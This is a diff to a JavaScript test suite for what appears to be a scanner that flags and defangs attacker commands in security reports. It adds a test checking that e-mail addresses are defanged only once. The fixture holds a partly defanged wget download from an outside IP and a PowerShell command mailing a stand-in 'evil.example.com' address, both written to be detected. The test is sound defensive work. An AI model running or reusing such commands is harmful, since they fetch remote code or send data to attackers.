@@ -408,3 +408,25 @@ test('T-0589: a dotted quad with a leading-zero part (9.4.0.030, 9.4.0.00, 01.2.
   });
   assert.deepStrictEqual(L.scanLine('lan 10.0.0.1 and 192.168.0.1', allow).flagged, [], 'a lone 0 is a valid part: private ranges still count as addresses (private, not flagged)');
 });
+
+/* R2-06 (T-0842): the ATTACKER-COMMAND-LINE token was defanged at construction
+   (defangForPrint when the finding was built) and defanged AGAIN at the print
+   site, which exempts only ATTACKER-COMMAND-BLOCK. defangForPrint's @-bracketing
+   is not idempotent, so an e-mail in the excerpt printed as ops[[@]]evil[.]...,
+   a form no convention produces and a reader can misparse as a mangled finding.
+   Fixture addresses are documentation ranges (RFC 5737). */
+test('an ATTACKER-COMMAND-LINE excerpt is defanged once, never twice', function () {
+  withTmp(function (tmp) {
+    var rep = path.join(tmp, 'reports', 'dbl'); fs.mkdirSync(rep, { recursive: true });
+    fs.writeFileSync(path.join(rep, 'index.md'),
+      '# t\n\n```\n[w]get http://198.51.100.17/a\npowershell -c "mail ops@evil.example.com"\n```\n');
+    var r = cli([rep]);
+    assert.strictEqual(r.status, 1, r.stdout);
+    var line = r.stdout.split('\n').filter(function (l) { return /ATTACKER-COMMAND-LINE/.test(l); })[0];
+    assert.ok(line, 'the fixture raises an ATTACKER-COMMAND-LINE finding');
+    assert.ok(line.indexOf('ops[@]evil[.]example[.]com') !== -1,
+      'the e-mail carries the one-pass defang: ' + line);
+    assert.ok(line.indexOf('[[@]]') === -1,
+      'the @ bracket must not be defanged a second time');
+  });
+});
